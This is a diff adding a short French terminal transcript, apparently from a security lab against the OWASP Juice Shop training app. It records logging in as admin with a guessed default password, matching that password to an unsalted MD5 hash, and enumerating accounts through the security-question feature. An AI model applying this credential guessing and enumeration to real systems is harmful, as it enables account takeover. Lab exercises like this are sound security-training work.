@@ -1,0 +1,19 @@
+# Transcript — VM srv-juice
+
+$ bash /root/projet/scripts/08-comptes-faibles.sh
+[2026-11-30 08:57:24 · 0.3s · code 0]
+=== Connexion avec le mot de passe deviné ===
+  admin@juice-sh.op / admin123 : HTTP 200
+  rôle     : admin
+  identité : 1 · admin@juice-sh.op
+  empreinte: 0192023a7bbd7325…
+
+=== Vérification hors ligne ===
+  md5(« admin123 ») : 0192023a7bbd7325…
+  hash du compte    : 0192023a7bbd7325…
+  identiques : mot de passe retrouvé sans force brute
+
+=== Énumération par la question secrète ===
+  admin@juice-sh.op        compte existant — question : Mother's maiden name?
+  absent@juice-sh.op       compte inconnu (réponse vide)
+
